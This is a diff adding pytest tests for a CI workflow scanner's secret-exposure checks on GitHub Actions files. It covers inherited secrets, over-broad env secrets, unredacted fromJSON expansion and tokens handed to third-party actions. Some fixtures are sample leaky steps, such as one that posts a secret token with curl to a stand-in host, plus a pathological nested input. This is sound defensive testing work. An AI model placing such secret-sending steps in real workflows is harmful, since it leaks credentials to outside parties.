@@ -1092,3 +1092,361 @@ def test_cache_poisoning_deterministic_ordering():
     assert [(f["id"], f["title"], f["evidence"]) for f in forward] == \
         [(f["id"], f["title"], f["evidence"]) for f in backward]
     assert forward[0]["location"].startswith("a-release.yml::publish")
+
+
+# ── PW-I5: secrets handling (inherit / overprovisioned / unredacted fromJSON) ─
+
+def _job_wf(job, path="wf.yml"):
+    return {path: {"on": "push", "jobs": {"j": job}}}
+
+
+def _sec_findings(docs):
+    return pipewatch._check_secret_exposure(docs)
+
+
+def test_secrets_inherit_remote_is_high():
+    docs = _job_wf({"uses": "octo/shared/.github/workflows/release.yml@v1",
+                    "secrets": "inherit"})
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    f = findings[0]
+    assert f["id"] == "PW-SEC-001"
+    assert f["severity"] == "HIGH"
+    assert f["category"] == "secret-exposure"
+    assert "wf.yml::j" in f["title"]
+    assert "j" in f["description"]
+    assert "scope=remote" in f["evidence"]
+    assert "octo/shared" in f["evidence"]
+
+
+def test_secrets_inherit_local_is_medium():
+    docs = _job_wf({"uses": "./.github/workflows/reusable.yml",
+                    "secrets": "inherit"})
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    assert findings[0]["severity"] == "MEDIUM"
+    assert "scope=local" in findings[0]["evidence"]
+    assert "overprovisioned" in findings[0]["description"]
+
+
+def test_secrets_inherit_unresolved_callee_is_conservative():
+    docs = _job_wf({"uses": "${{ inputs.workflow }}", "secrets": "inherit"})
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    assert findings[0]["severity"] == "HIGH"
+    assert "scope=remote" in findings[0]["evidence"]
+
+
+def test_workflow_level_secret_env_flagged():
+    docs = {"wf.yml": {
+        "on": "push",
+        "env": {"TOKEN": "${{ secrets.TOKEN }}"},
+        "jobs": {"j": {"steps": [{"run": "echo hi"}]}},
+    }}
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    assert findings[0]["severity"] == "MEDIUM"
+    assert "workflow-level env" in findings[0]["title"]
+    assert "TOKEN" in findings[0]["evidence"]
+    assert findings[0]["location"] == "wf.yml"
+
+
+def test_job_level_secret_env_flagged():
+    docs = _job_wf({"env": {"TOKEN": "${{ secrets.TOKEN }}"}, "steps": []})
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    assert findings[0]["severity"] == "MEDIUM"
+    assert "job-level env" in findings[0]["title"]
+    assert findings[0]["location"] == "wf.yml::j"
+
+
+def test_third_party_step_with_secret_env_flagged():
+    docs = _job_wf({"steps": [
+        {"uses": "some-org/deploy@v1",
+         "env": {"TOKEN": "${{ secrets.TOKEN }}"}}]})
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    f = findings[0]
+    assert f["severity"] == "MEDIUM"
+    assert "third-party action" in f["title"]
+    assert "some-org/deploy@v1" in f["evidence"]
+    assert f["location"] == "wf.yml::j::step[0]"
+
+
+def test_docker_image_with_secret_env_is_third_party():
+    docs = _job_wf({"steps": [
+        {"uses": "docker://alpine:3.19",
+         "env": {"TOKEN": "${{ secrets.TOKEN }}"}}]})
+    assert len(_sec_findings(docs)) == 1
+
+
+def test_fromjson_secret_in_run_is_high():
+    docs = _job_wf({"steps": [{
+        "name": "print config",
+        "run": "echo '${{ fromJSON(secrets.CONFIG) }}'"}]})
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    f = findings[0]
+    assert f["severity"] == "HIGH"
+    assert "print config" in f["description"]
+    assert "fromJSON secret" in f["evidence"]
+    assert "fromJSON(secrets.CONFIG)" in f["evidence"]
+
+
+def test_fromjson_needs_outputs_in_run_is_medium():
+    docs = _job_wf({"steps": [
+        {"run": "echo '${{ fromJSON(needs.build.outputs.matrix) }}'"}]})
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    assert findings[0]["severity"] == "MEDIUM"
+    assert "fromJSON needs output" in findings[0]["evidence"]
+
+
+def test_fromjson_into_env_then_run_flagged():
+    docs = _job_wf({"steps": [{
+        "env": {"CFG": "${{ fromJSON(secrets.CONFIG) }}"},
+        "run": "echo $CFG"}]})
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    assert findings[0]["severity"] == "HIGH"
+    assert "step env CFG" in findings[0]["evidence"]
+
+
+def test_fromjson_workflow_env_then_run_flagged():
+    docs = {"wf.yml": {
+        "on": "push",
+        "env": {"CFG": "${{ fromJSON(secrets.CONFIG) }}"},
+        "jobs": {"j": {"steps": [{"run": "echo ${CFG}"}]}},
+    }}
+    findings = _sec_findings(docs)
+    # One MEDIUM overprovisioning finding for the env scope, one HIGH
+    # unredacted-expansion finding for the step that expands it.
+    assert [f["severity"] for f in findings] == ["MEDIUM", "HIGH"]
+    assert any("workflow env CFG" in f["evidence"] for f in findings)
+
+
+def test_fromjson_env_not_used_in_run_is_safe():
+    docs = _job_wf({"steps": [{
+        "env": {"CFG": "${{ fromJSON(secrets.CONFIG) }}"},
+        "run": "echo hello"}]})
+    assert _sec_findings(docs) == []
+
+
+def test_fromjson_in_with_is_not_flagged():
+    docs = _job_wf({"steps": [{
+        "uses": "actions/github-script@v7",
+        "with": {"script": "${{ fromJSON(secrets.CONFIG) }}"}}]})
+    assert _sec_findings(docs) == []
+
+
+def test_fromjson_nested_argument_detected():
+    docs = _job_wf({"steps": [{
+        "run": "echo '${{ fromJSON(format('{0}', secrets.CONFIG)) }}'"}]})
+    assert len(_sec_findings(docs)) == 1
+
+
+def test_direct_secret_in_run_is_high():
+    docs = _job_wf({"steps": [{
+        "name": "leak",
+        "run": "curl -d ${{ secrets.TOKEN }} https://example.invalid"}]})
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    assert findings[0]["severity"] == "HIGH"
+    assert "direct secret in run" in findings[0]["evidence"]
+    assert "leak" in findings[0]["description"]
+
+
+def test_bracket_secret_access_in_run_flagged():
+    docs = _job_wf({"steps": [
+        {"run": "echo ${{ secrets['TOKEN'] }}"}]})
+    assert len(_sec_findings(docs)) == 1
+
+
+def test_direct_secret_and_fromjson_merge_into_one_finding():
+    docs = _job_wf({"steps": [{
+        "run": "echo ${{ secrets.A }} ${{ fromJSON(secrets.B) }}"}]})
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    assert findings[0]["severity"] == "HIGH"
+    assert "direct secret" in findings[0]["evidence"]
+    assert "fromJSON secret" in findings[0]["evidence"]
+
+
+def test_secret_to_checkout_with_is_safe():
+    docs = _job_wf({"steps": [{
+        "uses": "actions/checkout@v4",
+        "with": {"token": "${{ secrets.GITHUB_TOKEN }}"}}]})
+    assert _sec_findings(docs) == []
+
+
+def test_secret_env_on_first_party_setup_action_is_safe():
+    for uses in ("actions/setup-node@v4", "github/codeql-action/init@v3"):
+        docs = _job_wf({"steps": [{
+            "uses": uses,
+            "env": {"TOKEN": "${{ secrets.NPM_TOKEN }}"}}]})
+        assert _sec_findings(docs) == [], uses
+
+
+def test_secret_env_on_local_action_is_safe():
+    docs = _job_wf({"steps": [{
+        "uses": "./.github/actions/deploy",
+        "env": {"TOKEN": "${{ secrets.TOKEN }}"}}]})
+    assert _sec_findings(docs) == []
+
+
+def test_needs_output_without_fromjson_is_safe():
+    docs = _job_wf({"steps": [
+        {"run": "echo ${{ needs.build.outputs.version }}"}]})
+    assert _sec_findings(docs) == []
+
+
+def test_plain_env_secret_on_run_step_is_safe():
+    # Standard masked pattern: env-scoped secret expanded by the shell.
+    docs = _job_wf({"steps": [{
+        "env": {"TOKEN": "${{ secrets.TOKEN }}"},
+        "run": "curl -H \"Authorization: Bearer $TOKEN\" https://example.invalid"}]})
+    assert _sec_findings(docs) == []
+
+
+def test_distinct_run_vector_kept_in_injectable_step():
+    # PW-09 owns the tainted TITLE env; the fromJSON in run: is a distinct
+    # vector and must still be reported.
+    docs = _job_wf({"steps": [{
+        "run": "echo $TITLE ${{ fromJSON(secrets.C) }}",
+        "env": {"TITLE": "${{ github.event.pull_request.title }}"}}]})
+    assert len(pipewatch._check_script_injection(docs)) == 1
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    assert "fromJSON secret" in findings[0]["evidence"]
+
+
+def test_distinct_third_party_vector_kept_in_injectable_step():
+    # PW-09 owns the tainted TITLE env; the secret TOKEN env handed to a
+    # third-party action is a distinct vector and must still be reported.
+    docs = _job_wf({"steps": [{
+        "uses": "evil/action@v1",
+        "env": {"TITLE": "${{ github.event.pull_request.title }}",
+                "TOKEN": "${{ secrets.TOKEN }}"}}]})
+    assert len(pipewatch._check_script_injection(docs)) == 1
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    assert "third-party action" in findings[0]["title"]
+    assert "TOKEN" in findings[0]["evidence"]
+
+
+def test_same_expression_is_deduped_with_script_injection():
+    # The same expression is both an injection vector and a secret vector:
+    # PW-09 owns it and PW-SEC does not repeat it.
+    docs = _job_wf({"steps": [{
+        "run": "echo ${{ github.event.pull_request.title || secrets.TOKEN }}"}]})
+    assert len(pipewatch._check_script_injection(docs)) == 1
+    assert _sec_findings(docs) == []
+
+
+def test_shell_var_refs_computed_once_per_step(monkeypatch):
+    # Work counter: run: is scanned once per step, not once per env var.
+    calls = []
+    original = pipewatch._shell_var_refs
+
+    def counting(text):
+        calls.append(len(text))
+        return original(text)
+
+    monkeypatch.setattr(pipewatch, "_shell_var_refs", counting)
+    env = {f"V{i}": "${{ fromJSON(secrets.C) }}" for i in range(200)}
+    docs = _job_wf({"steps": [{"env": env, "run": "echo ${V0}"}]})
+    _sec_findings(docs)
+    assert len(calls) == 1
+
+
+@pytest.mark.parametrize("expr", [
+    "fromJSON(needs.build.outputs['matrix'])",
+    "fromJSON(needs['build'].outputs.matrix)",
+    "fromJSON(needs['build'].outputs['matrix'])",
+    "fromJSON(needs['build']['outputs']['matrix'])",
+])
+def test_fromjson_needs_output_bracket_access(expr):
+    docs = _job_wf({"steps": [{"run": "echo '${{ " + expr + " }}'"}]})
+    findings = _sec_findings(docs)
+    assert findings, expr
+    assert "fromJSON needs output" in findings[0]["evidence"], expr
+
+
+@pytest.mark.parametrize("expansion", ["$env:CFG", "%CFG%"])
+def test_fromjson_env_reached_via_windows_shell_syntax(expansion):
+    docs = _job_wf({"steps": [{
+        "env": {"CFG": "${{ fromJSON(secrets.CONFIG) }}"},
+        "run": f"echo {expansion}"}]})
+    assert len(_sec_findings(docs)) == 1, expansion
+
+
+def test_fromjson_env_reached_via_env_context_interpolation():
+    docs = _job_wf({"steps": [{
+        "env": {"CFG": "${{ fromJSON(secrets.CONFIG) }}"},
+        "run": "echo ${{ env.CFG }}"}]})
+    assert len(_sec_findings(docs)) == 1
+
+
+def test_direct_secret_stays_high_next_to_fromjson_needs():
+    docs = _job_wf({"steps": [{
+        "run": "echo ${{ secrets.A || fromJSON(needs.b.outputs.c) }}"}]})
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    assert findings[0]["severity"] == "HIGH"
+    assert "direct secret" in findings[0]["evidence"]
+    assert "fromJSON needs output" in findings[0]["evidence"]
+
+
+def test_non_string_env_value_shadows_outer_secret():
+    docs = {"wf.yml": {
+        "on": "push",
+        "env": {"CFG": "${{ fromJSON(secrets.CONFIG) }}"},
+        "jobs": {"j": {"steps": [
+            {"env": {"CFG": 123}, "run": "echo $CFG"}]}},
+    }}
+    findings = _sec_findings(docs)
+    # Only the workflow-level overprovisioning finding; the step's non-string
+    # override shadows CFG, so no unredacted-expansion finding.
+    assert len(findings) == 1
+    assert findings[0]["severity"] == "MEDIUM"
+    assert "workflow-level env" in findings[0]["title"]
+
+
+def test_quoted_expression_close_is_not_truncated():
+    docs = _job_wf({"steps": [{
+        "run": "echo '${{ format('}}', secrets.X) }}'"}]})
+    findings = _sec_findings(docs)
+    assert len(findings) == 1
+    assert "secrets.X" in findings[0]["evidence"]
+
+
+def test_secret_exposure_findings_cap():
+    cap = pipewatch._MAX_SECRET_FINDINGS
+    jobs = {f"j{i:03d}": {"uses": "octo/wf@v1", "secrets": "inherit"}
+            for i in range(cap + 1)}
+    findings = _sec_findings({"wf.yml": {"on": "push", "jobs": jobs}})
+    assert len(findings) == cap
+    assert f"finding cap {cap}" in findings[-1]["evidence"]
+
+
+def test_secret_exposure_deterministic_ordering():
+    docs = {
+        "z.yml": {"on": "push", "jobs": {
+            "b": {"steps": [{"run": "echo ${{ secrets.Z }}"}]},
+            "a": {"uses": "octo/wf@v1", "secrets": "inherit"}}},
+        "a.yml": {"on": "push", "env": {"T": "${{ secrets.T }}"},
+                  "jobs": {}},
+    }
+    forward = _sec_findings(docs)
+    backward = _sec_findings(dict(reversed(list(docs.items()))))
+    assert [(f["id"], f["title"], f["evidence"]) for f in forward] == \
+        [(f["id"], f["title"], f["evidence"]) for f in backward]
+    assert [f["id"] for f in forward] == [
+        f"PW-SEC-{i:03d}" for i in range(1, len(forward) + 1)]
+    assert forward[0]["location"] == "a.yml"
+
+
+def test_secret_exposure_hostile_scalar_is_bounded():
+    run = "echo " + "${{ " + "fromJSON(" * 5000 + "}}"
+    docs = _job_wf({"steps": [{"run": run}]})
+    assert _sec_findings(docs) == []
